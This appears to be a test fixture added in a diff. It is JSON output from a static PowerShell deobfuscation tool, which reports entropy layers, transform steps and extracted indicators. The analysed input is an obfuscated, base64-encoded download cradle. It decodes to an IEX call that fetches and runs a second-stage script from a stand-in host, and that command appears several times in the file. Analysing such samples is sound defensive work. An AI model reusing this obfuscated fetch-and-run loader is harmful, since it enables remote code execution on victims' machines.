@@ -1,0 +1,139 @@
+{
+  "entropy_summary": {
+    "average": 4.8157,
+    "collapse_detected": false,
+    "delta": 0.1436,
+    "final": 4.8875,
+    "initial": 4.7439,
+    "ioc_count": 2,
+    "layers": [
+      {
+        "confidence": 1.0,
+        "depth": 0,
+        "entropy": 4.7439,
+        "transform": "input"
+      },
+      {
+        "confidence": 0.93,
+        "depth": 1,
+        "entropy": 4.8875,
+        "transform": "powershell_deobfuscate"
+      }
+    ],
+    "main_chain": [
+      "input",
+      "powershell_deobfuscate"
+    ],
+    "max": 4.8875,
+    "max_depth": 1,
+    "min": 4.7439,
+    "nodes": 2,
+    "powershell_cleaned": true,
+    "transform_steps": 1,
+    "truncated": false
+  },
+  "input": "& (\"I`E`X\") ([Convert]::FromBase64String('SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AYgBhAGMAawB0AGkAYwBrAC4AZQB4AGEAbQBwAGwAZQAuAG8AcgBnAC8AcwB0AGEAZwBlADIALgBwAHMAMQAnACkA'))\n",
+  "iocs": [
+    {
+      "layers": [
+        "1:powershell_deobfuscate"
+      ],
+      "type": "url",
+      "value": "http://backtick.example.org/stage2.ps1"
+    },
+    {
+      "layers": [
+        "1:powershell_deobfuscate"
+      ],
+      "type": "domain",
+      "value": "backtick.example.org"
+    }
+  ],
+  "tree": {
+    "bytes": 278,
+    "children": [
+      {
+        "bytes": 84,
+        "children": [],
+        "confidence": 0.93,
+        "depth": 1,
+        "detail": "4 static transforms; script not executed",
+        "english_likeness": 0.7709,
+        "entropy": 4.8875,
+        "id": "0.1",
+        "iocs": [
+          {
+            "type": "url",
+            "value": "http://backtick.example.org/stage2.ps1"
+          },
+          {
+            "type": "domain",
+            "value": "backtick.example.org"
+          }
+        ],
+        "label": "PowerShell static cleanup",
+        "local_confidence": 0.93,
+        "notes": [],
+        "output": "(New-Object Net.WebClient).DownloadString('http://backtick.example.org/stage2.ps1')\n",
+        "output_encoding": "text",
+        "powershell": {
+          "cleaned_script": "(New-Object Net.WebClient).DownloadString('http://backtick.example.org/stage2.ps1')\n",
+          "detected_indicators": [
+            "FromBase64String",
+            "Backtick insertion"
+          ],
+          "transformed": true,
+          "transforms": [
+            {
+              "action": "decode_frombase64",
+              "after": "'IEX (New-Object Net.WebClient).DownloadString(''http://backtick.example.org/stage2.ps1'')'",
+              "before": "[Convert]::FromBase64String('SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AYgBhAGMAawB0AGkAYwBrAC4AZQB4AGEAbQBwAGwAZQAuAG8AcgBnAC8AcwB0AGEAZwBlADIALgBwAHMAMQAnACkA')",
+              "explanation": "Decoded [Convert]::FromBase64String payload as utf-16-le.",
+              "step": 1
+            },
+            {
+              "action": "remove_backticks",
+              "after": "& (\"IEX\") ('IEX (New-Object Net.WebClient).DownloadString(''http://backtick.example.org/stage2.ps1'')')\n",
+              "before": "& (\"I`E`X\") ('IEX (New-Object Net.WebClient).DownloadString(''http://backtick.example.org/stage2.ps1'')')\n",
+              "explanation": "Removed 2 noise backtick escape(s) inserted inside tokens.",
+              "step": 2
+            },
+            {
+              "action": "resolve_call_operator",
+              "after": "IEX ('IEX (New-Object Net.WebClient).DownloadString(''http://backtick.example.org/stage2.ps1'')')\n",
+              "before": "& (\"IEX\") ('IEX (New-Object Net.WebClient).DownloadString(''http://backtick.example.org/stage2.ps1'')')\n",
+              "explanation": "Removed 1 call operator around constant string(s).",
+              "step": 3
+            },
+            {
+              "action": "unwrap_iex",
+              "after": "(New-Object Net.WebClient).DownloadString('http://backtick.example.org/stage2.ps1')\n",
+              "before": "IEX ('IEX (New-Object Net.WebClient).DownloadString(''http://backtick.example.org/stage2.ps1'')')\n",
+              "explanation": "Unwrapped 2 IEX/Invoke-Expression layer(s); content shown, not executed.",
+              "step": 4
+            }
+          ],
+          "warnings": []
+        },
+        "printable_ratio": 1.0,
+        "stop_reason": "terminal-transform",
+        "transform": "powershell_deobfuscate"
+      }
+    ],
+    "confidence": 1.0,
+    "depth": 0,
+    "detail": "278 input bytes",
+    "english_likeness": 0.538,
+    "entropy": 4.7439,
+    "id": "0",
+    "iocs": [],
+    "label": "Input",
+    "local_confidence": 1.0,
+    "notes": [],
+    "output": "& (\"I`E`X\") ([Convert]::FromBase64String('SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AYgBhAGMAawB0AGkAYwBrAC4AZQB4AGEAbQBwAGwAZQAuAG8AcgBnAC8AcwB0AGEAZwBlADIALgBwAHMAMQAnACkA'))\n",
+    "output_encoding": "text",
+    "printable_ratio": 1.0,
+    "stop_reason": null,
+    "transform": "input"
+  }
+}
